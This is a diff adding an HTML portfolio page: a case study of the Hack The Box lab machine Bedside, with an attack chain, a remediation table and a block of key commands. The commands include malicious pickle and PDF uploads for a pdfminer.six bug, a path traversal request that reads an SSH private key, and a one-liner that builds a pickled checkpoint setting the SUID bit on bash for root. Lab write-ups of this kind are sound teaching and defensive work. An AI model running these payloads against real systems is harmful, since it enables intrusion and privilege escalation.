@@ -1,0 +1,132 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="Bedside (Hack The Box, Medium Linux) case study: an unauthenticated research upload feeding a pdfminer.six CMap pickle bug (CVE-2025-64512), a path traversal in an internal image viewer that leaks an SSH key, and a root trainer loading an attacker-written PyTorch checkpoint.">
+  <title>Bedside case study | ktito254</title>
+  <link rel="stylesheet" href="../assets/css/styles.css">
+  <script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap nav">
+      <a class="brand" href="../index.html" aria-label="Portfolio home">
+        <span>ktito254<span class="accent">//</span>lab</span>
+      </a>
+      <button class="nav-toggle" type="button" aria-label="Open navigation" aria-controls="nav-links">Menu</button>
+      <ul class="nav-links" id="nav-links">
+        <li><a href="../index.html">Home</a></li>
+        <li><a href="bedside.html" aria-current="page">Case studies</a></li>
+        <li><a href="../index.html#approach">Approach</a></li>
+      </ul>
+    </div>
+  </header>
+  <main id="main">
+    <section class="hero">
+      <div class="wrap">
+        <p class="breadcrumb"><a href="../index.html">Home</a> / Case studies / Bedside</p>
+        <p class="eyebrow">Hack The Box, authorized lab engagement</p>
+        <h1>Bedside <span class="glow">/ Medium Linux</span></h1>
+        <p class="lede">A research portal accepted medical files from anyone and converted them on the server, so an uploaded PDF could name a pickle the attacker had also uploaded and have it executed. The worker container shared a volume with the host and could reach a development image viewer that walked out of its own root, which leaked a private SSH key. The host account had one sudo right, a training script that loaded model checkpoints with pickle enabled, from the same volume the container could write.</p>
+        <div class="btn-row">
+          <a class="btn btn-primary" href="../docs/bedside-writeup.md">Technical writeup</a>
+          <a class="btn btn-secondary" href="../docs/bedside-poc.py">Proof of concept</a>
+          <a class="btn btn-secondary" href="../docs/bedside-assessment-report.md">Stakeholder report</a>
+        </div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">01 / Result</p>
+          <h2>What was achieved</h2>
+        </div>
+        <div class="grid grid-3">
+          <article class="card"><h3>Unauthenticated RCE</h3><p>A hidden research vhost converts uploads with pdfminer.six. A crafted PDF pointed its font encoding at an uploaded CMap pickle, and the worker executed it inside its container within thirty seconds.</p><span class="tag hot">CVE-2025-64512</span></article>
+          <article class="card"><h3>Container to host</h3><p>The worker could reach a development image viewer on the host gateway. A path traversal read the passwd file and then one user's private SSH key, which gave host access and the user flag.</p><span class="tag good">user</span></article>
+          <article class="card"><h3>Root via a checkpoint</h3><p>The host account could run a MONAI trainer under sudo. It loaded the newest checkpoint with pickle enabled, and the container could write to that shared volume, so a crafted checkpoint ran as root.</p><span class="tag hot">root</span></article>
+        </div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">02 / Attack chain</p>
+          <h2>How the box fell</h2>
+          <p>Public writeups supplied the route and the CVE identifiers. Every step was re-executed and verified against the assigned lab host.</p>
+        </div>
+        <ol class="steps">
+          <li class="step"><strong>Find the second application</strong><span>Only SSH and Apache answered. Unknown virtual hosts redirect to the main site with a body that grows with the hostname, so size filtering misleads. Filtering on status and title found research.bedside.htb, an upload portal with no login.</span></li>
+          <li class="step"><strong>Read the header</strong><span>The upload response carries X-Powered-By: pdfminer.six, and the portal promises conversion before training. Parsing anonymous documents server side is the vulnerability, and the library version makes it exploitable.</span></li>
+          <li class="step"><strong>Feed the parser</strong><span>A gzipped pickle provides __reduce__, uploaded twice because pdfminer appends .pickle.gz to the name. The PDF names that file in a Type0 font's Encoding entry, with slashes hex-escaped, and the worker executes it on its next pass.</span></li>
+          <li class="step"><strong>Use the container as a position</strong><span>The worker has no capabilities and no Docker socket, but it shares /datastore with the host and can reach an image viewer on the Docker gateway. A path traversal in that viewer reads the passwd file and a private key in a home directory.</span></li>
+          <li class="step"><strong>Land on the host</strong><span>SSH with the recovered key gives a normal user and the user flag. The only sudo right is a training script that reads the shared datastore.</span></li>
+          <li class="step"><strong>Win the race with the dataloader</strong><span>The PDF watcher keeps writing tiny text files that the trainer tries to load as images, which crashes it before it reaches the checkpoint. A cleanup loop in the container plus one valid image keeps the run alive long enough.</span></li>
+          <li class="step"><strong>Load the checkpoint</strong><span>The container has no torch, so the checkpoint is written by hand as a zip with archive/data.pkl. The trainer loads it as root with pickle enabled, the payload sets the SUID bit on bash, and the root flag follows.</span></li>
+        </ol>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">03 / Findings</p>
+          <h2>Weaknesses and fixes</h2>
+        </div>
+        <div class="table-wrap">
+        <table>
+          <thead><tr><th>Finding</th><th>Severity</th><th>Remediation</th></tr></thead>
+          <tbody>
+            <tr><td>Unauthenticated upload that parses documents server side</td><td class="sev critical">Critical</td><td>Require authentication and convert files in a sandbox with no network and no shared mounts.</td></tr>
+            <tr><td>Vulnerable pdfminer.six allows CMap pickle execution</td><td class="sev critical">Critical</td><td>Pin and patch. Treat any parser that deserialises input as code execution.</td></tr>
+            <tr><td>Worker shares a writable volume with the host</td><td class="sev high">High</td><td>Separate volumes by trust level and give the converter no host route.</td></tr>
+            <tr><td>Internal development server exposes a path traversal</td><td class="sev critical">Critical</td><td>Do not publish dev servers to container networks; normalise paths and allowlist files.</td></tr>
+            <tr><td>Private SSH key readable in a home directory</td><td class="sev high">High</td><td>Keys at 0600 and passphrase protected, held where service accounts cannot read them.</td></tr>
+            <tr><td>Root trainer loads checkpoints with weights_only disabled</td><td class="sev critical">Critical</td><td>Use weights_only=True, verify signatures, and load only from a root-owned path.</td></tr>
+            <tr><td>Unprivileged container can write the input to a root process</td><td class="sev critical">Critical</td><td>Never let a container influence data a root process executes.</td></tr>
+            <tr><td>NOPASSWD sudo on a script that reads attacker-writable data</td><td class="sev high">High</td><td>Scope sudo tightly and audit every input path of the approved script.</td></tr>
+          </tbody>
+        </table>
+        </div>
+        <div class="callout"><p>Defensive lesson: two of the four steps were the same bug in different clothes. A document was deserialised by the parser, and a model file was deserialised by the trainer. The other two were boundaries that looked solid: a container reading host files through a development service, and a container writing the data root executes.</p></div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">04 / Evidence</p>
+          <h2>Key commands</h2>
+        </div>
+        <pre><code># the vhost filter has to use status and title, not size
+ffuf -u http://bedside.htb/ -H 'Host: FUZZ.bedside.htb' -w subdomains.txt -ac
+
+# pickle and PDF: the encoding name is a PDF name, so slashes are hex escaped
+python3 make_pickle.py &amp;&amp; cp pwn.pickle.gz pwn.pickle.gz.pickle.gz
+python3 make_pdf.py "/var/www/research.bedside.htb/uploads/pwn" evil.pdf
+curl -F 'uploadFile=@pwn.pickle.gz;pwn.pickle.gz' http://research.bedside.htb/
+curl -F 'uploadFile=@evil.pdf;evil.pdf' http://research.bedside.htb/
+
+# from inside the worker container: traversal on the host gateway viewer
+curl --path-as-is -s 'http://172.17.0.1:3000/../../../../home/developer/.ssh/id_rsa'
+
+# the sudo right, and the loader that executes the checkpoint as root
+sudo -n -l    # (ALL) NOPASSWD: /usr/bin/python3 /opt/trainer/bedside_trainer.py
+
+# a torch archive, not a bare pickle: archive/data.pkl plus archive/version
+python3 -c "import zipfile,pickle,os; \
+  cls=type('E',(),{'__reduce__':lambda s:(os.system,('chmod +s /bin/bash',))}); \
+  z=zipfile.ZipFile('zzz_evil.pt','w'); \
+  z.writestr('archive/data.pkl',pickle.dumps({'model':cls()})); \
+  z.writestr('archive/version',pickle.dumps(1001)); z.close()"
+
+# keep the dataloader fed and clean, then trigger
+sudo -n /usr/bin/python3 /opt/trainer/bedside_trainer.py
+/bin/bash -p -c 'id'</code></pre>
+        <p class="lede" style="margin-top:1.5rem">Full detail is in the <a href="../docs/bedside-writeup.md">technical writeup</a> and <a href="../docs/bedside-poc.py">PoC</a>.</p>
+      </div>
+    </section>
+  </main>
+  <footer class="site-footer"><div class="wrap"><span>Bedside case study, ktito254</span><span>Authorized lab work only</span></div></footer>
+</body>
+</html>
